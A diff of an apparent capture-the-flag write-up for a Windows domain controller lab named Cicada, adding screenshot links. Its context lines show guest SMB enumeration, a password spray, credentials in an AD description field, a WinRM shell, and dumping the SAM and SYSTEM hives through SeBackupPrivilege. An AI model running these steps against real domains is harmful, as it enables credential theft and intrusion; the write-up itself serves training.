@@ -89,6 +89,8 @@ SMB  10.129.102.130  445  CICADA-DC  [-] Error getting user: list index out of r
 SMB  10.129.102.130  445  CICADA-DC  [-] Error enumerating shares: STATUS_USER_SESSION_DELETED
 ```
 
+![Anonymous SMB: access denied](/images/writeups/cicada/1.png)
+
 That failed. Windows also has a built-in guest account, which is normally turned off. I tried it with an empty password.
 
 ```bash
@@ -109,6 +111,8 @@ SMB  10.129.102.130  445  CICADA-DC  NETLOGON                        Logon serve
 SMB  10.129.102.130  445  CICADA-DC  SYSVOL                          Logon server share
 ```
 
+![Guest login: HR share readable](/images/writeups/cicada/2.png)
+
 Guest works here. `HR` and `DEV` are not standard shares, and `HR` is open to me.
 
 ```bash
@@ -124,6 +128,8 @@ smb: \> dir
                 4168447 blocks of size 4096. 472303 blocks available
 smb: \> get "Notice from HR.txt"
 ```
+
+![HR share contents](/images/writeups/cicada/3.png)
 
 It is a letter for new employees:
 
@@ -205,6 +211,8 @@ impacket-lookupsid 'cicada.htb/guest'@cicada.htb -no-pass
 1601: CICADA\emily.oscars (SidTypeUser)
 ```
 
+![lookupsid output](/images/writeups/cicada/4.png)
+
 I only need the users, so I ran it again, kept the lines with `SidTypeUser` and cut out everything around the name.
 
 ```bash
@@ -212,6 +220,8 @@ impacket-lookupsid 'cicada.htb/guest'@cicada.htb -no-pass \
   | grep 'SidTypeUser' \
   | sed 's/.*\\\(.*\) (SidTypeUser)/\1/' > users.txt
 ```
+
+![users.txt created](/images/writeups/cicada/5.png)
 
 ### One password, every user
 
@@ -231,6 +241,8 @@ SMB  10.129.102.130  445  CICADA-DC  [-] cicada.htb\sarah.dantelia:Cicada$M6Corp
 SMB  10.129.102.130  445  CICADA-DC  [+] cicada.htb\michael.wrightson:Cicada$M6Corpb*@Lp#nZp!8
 ```
 
+![Password spray: michael.wrightson hits](/images/writeups/cicada/6.png)
+
 `michael.wrightson` still uses the default password. CrackMapExec stops at the first hit, so this run says nothing about David and Emily.
 
 ### A mistake in my own notes
@@ -244,6 +256,8 @@ crackmapexec smb cicada.htb -u michael -p '' --shares
 ```
 SMB  10.129.102.130  445  CICADA-DC  [+] cicada.htb\michael:
 ```
+
+![CrackMapExec with the username michael and an empty password, showing the same shares as guest](/images/writeups/cicada/7.png)
 
 That is not his username, and there is no password. The server still answered with a green `[+]` and exactly the shares guest had. With the guest account turned on, Windows lets an unknown name in as guest. So this was never a test of Michael's account, only guest with another name on it.
 
@@ -270,6 +284,8 @@ SMB  10.129.102.130  445  CICADA-DC  cicada.htb\michael.wrightson
 SMB  10.129.102.130  445  CICADA-DC  cicada.htb\david.orelious         Just in case I forget my password is aRt$Lp#7t*VQ!3
 SMB  10.129.102.130  445  CICADA-DC  cicada.htb\emily.oscars
 ```
+
+![AD users: david.orelious has password in description](/images/writeups/cicada/8.png)
 
 David left himself a reminder. The description field looks private, but every user in the domain can read it.
 
@@ -299,6 +315,8 @@ SMB  10.129.102.130  445  CICADA-DC  NETLOGON        READ            Logon serve
 SMB  10.129.102.130  445  CICADA-DC  SYSVOL          READ            Logon server share
 ```
 
+![David has READ on DEV share](/images/writeups/cicada/9.png)
+
 He can, and there is one file in it.
 
 ```bash
@@ -314,6 +332,8 @@ smb: \> ls
                 4168447 blocks of size 4096. 471151 blocks available
 smb: \> get Backup_script.ps1
 ```
+
+![DEV share: Backup_script.ps1 found](/images/writeups/cicada/10.png)
 
 ```powershell
 $sourceDirectory = "C:\smb"
@@ -353,6 +373,8 @@ SMB  10.129.102.130  445  CICADA-DC  NETLOGON        READ            Logon serve
 SMB  10.129.102.130  445  CICADA-DC  SYSVOL          READ            Logon server share
 ```
 
+![Emily: ADMIN$ access confirmed](/images/writeups/cicada/11.png)
+
 `ADMIN$` and `C$` are open to her, and those are not for normal users. That made her worth trying on the WinRM port I had saved from the scan.
 
 ```bash
@@ -364,7 +386,11 @@ Info: Establishing connection to remote endpoint
 *Evil-WinRM* PS C:\Users\emily.oscars.CICADA\Documents>
 ```
 
+![Evil-WinRM shell as Emily](/images/writeups/cicada/12.png)
+
 `user.txt` is on her desktop.
+
+![user.txt captured](/images/writeups/cicada/userflag.png)
 
 ---
 
@@ -387,6 +413,8 @@ SeChangeNotifyPrivilege       Bypass traverse checking       Enabled
 SeIncreaseWorkingSetPrivilege Increase a process working set Enabled
 ```
 
+![SeBackupPrivilege enabled](/images/writeups/cicada/priv.png)
+
 ### Why this leads to Administrator
 
 A backup program has to read every file, also files its user normally may not open. That is what `SeBackupPrivilege` is for: Windows skips the permission check when reading. Whoever has it can copy the most protected files on the machine.
@@ -401,6 +429,8 @@ reg save hklm\sam sam
 download sam
 download system
 ```
+
+![SAM and SYSTEM downloaded](/images/writeups/cicada/13.png)
 
 Back on my own machine I combined the two.
 
@@ -441,6 +471,8 @@ Mode                LastWriteTime         Length Name
 ----                -------------         ------ ----
 -ar---        10/3/2025  11:31 AM             34 root.txt
 ```
+
+![root.txt as Administrator](/images/writeups/cicada/root.png)
 
 ---
 
